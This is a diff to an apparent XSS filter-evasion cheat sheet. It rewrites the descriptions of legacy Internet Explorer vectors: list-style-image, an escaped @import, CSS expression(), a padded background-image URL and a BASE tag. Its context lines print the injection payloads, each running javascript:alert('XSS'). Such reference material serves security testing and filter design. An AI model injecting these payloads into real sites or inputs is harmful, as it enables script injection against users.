@@ -771,7 +771,7 @@ The deprecated `DYNSRC` image attribute was introduced by IE; the JavaScript URL
 
 #### List-style-image
 
-The original sheet describes this `javascript:` CSS image-URL example as IE-specific.
+Only old IE ran a `javascript:` URL set as a list bullet image.
 
 ```html
 <STYLE>li {list-style-image: url("javascript:alert('XSS')");}</STYLE><UL><LI>XSS</br>
@@ -787,7 +787,7 @@ IE-era `vbscript:` URL handling is not supported as an ordinary feature of moder
 
 #### STYLE Tags that Breaks Up JavaScript for XSS
 
-The original sheet records this obfuscated style sheet variant as causing repeated alerts in old IE.
+Old IE ran this escaped `@import` URL, sometimes in an endless loop of alerts.
 
 ```html
 <STYLE>@im\port'\ja\vasc\ript:alert("XSS")';</STYLE>
@@ -805,7 +805,7 @@ Obfuscation of the proprietary CSS `expression()` syntax used in old IE document
 
 #### IMG STYLE with Expressions
 
-An obfuscated old-IE CSS expression variant; the original sheet notes repeated alerts.
+An obfuscated CSS `expression()` variant that could send old IE into a loop of alerts.
 
 ```html
 exp/*<A STYLE='no\xss:noxss("*//*");
@@ -830,7 +830,7 @@ Old IE supported `behavior:` references to HTML Component (`.htc`) files; behavi
 
 #### DIV Background-image Plus Extra Characters
 
-The original sheet describes IE-specific handling of extra characters in a CSS image URL.
+Old IE accepted extra characters, such as spaces, control characters, and quotes, between `url(` and the `javascript:` URL, which helped slip past filters.
 
 ```html
 <DIV STYLE="background-image: url(javascript:alert('XSS'))">
@@ -856,7 +856,7 @@ IE conditional comments were interpreted in older Trident document modes.
 
 #### BASE Tag (historical IE behavior)
 
-The original sheet reports this `javascript:` base-URL behavior for IE; it depends on relative URL resolution and legacy security settings.
+In some configurations, old IE resolved relative image paths, like `images/image.jpg`, against a `javascript:` base URL. The `//` comments out the rest of the path.
 
 ```html
 <BASE HREF="javascript:alert('XSS');//">
